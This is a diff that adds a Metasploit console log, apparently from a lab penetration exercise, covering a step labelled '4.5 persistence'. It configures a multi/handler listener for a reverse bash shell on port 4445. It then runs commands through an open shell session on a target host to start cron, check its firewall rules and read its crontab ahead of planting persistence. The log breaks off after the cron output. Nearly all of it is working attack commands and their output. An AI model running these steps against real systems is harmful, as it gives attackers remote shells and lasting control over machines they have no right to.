@@ -1,0 +1,35 @@
+resource (/tmp/p4.rc)> echo === 4.5 persistence: the listener first ===
+[*] exec: echo === 4.5 persistence: the listener first ===
+
+=== 4.5 persistence: the listener first ===
+resource (/tmp/p4.rc)> use exploit/multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+resource (/tmp/p4.rc)> set PAYLOAD cmd/unix/reverse_bash
+PAYLOAD => cmd/unix/reverse_bash
+resource (/tmp/p4.rc)> set LPORT 4445
+LPORT => 4445
+resource (/tmp/p4.rc)> set ExitOnSession false
+ExitOnSession => false
+resource (/tmp/p4.rc)> exploit -j
+[*] Exploit running as background job 1.
+[*] Exploit completed, but no session was created.
+resource (/tmp/p4.rc)> sleep 8
+[*] Started reverse TCP handler on 192.168.175.131:4445 
+resource (/tmp/p4.rc)> jobs -l
+
+Jobs
+====
+
+  Id  Name                    Payload                Payload opts
+  --  ----                    -------                ------------
+  1   Exploit: multi/handler  cmd/unix/reverse_bash  tcp://192.168.175.131:4445
+
+resource (/tmp/p4.rc)> echo === 4.5 cron running and no firewall in the way, on the target ===
+[*] exec: echo === 4.5 cron running and no firewall in the way, on the target ===
+
+=== 4.5 cron running and no firewall in the way, on the target ===
+resource (/tmp/p4.rc)> sessions -i 2 -c "/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null"
+[*] Running '/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null' on shell session 2 (192.168.175.135)
+ * Starting periodic command scheduler crond
+   ...fail!
+root      4514  0.0  0.0   2104   896 ?        Ss   04:38   0:00 /usr/sbin/cron
